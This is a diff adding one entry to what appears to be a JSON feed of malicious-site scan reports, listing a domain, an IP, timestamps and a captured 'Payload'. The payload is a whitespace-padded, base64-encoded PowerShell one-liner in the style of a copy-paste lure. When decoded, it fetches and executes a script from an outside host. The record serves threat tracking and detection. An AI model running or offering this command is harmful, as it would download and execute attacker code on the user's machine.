@@ -347,5 +347,18 @@
     ],
     "ReportId": "cmxqzjsnk02zz0omlsr1z9hw6",
     "ScannedAt": "2026-12-17T03:14:17.757000+00:00"
+  },
+  {
+    "UrlDomain": "themarshalltaxgroup.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [],
+    "IP": [
+      "67.205.45.238"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxr823d003l10omlkohykuke",
+    "ScannedAt": "2026-12-17T07:12:28.349000+00:00"
   }
 ]
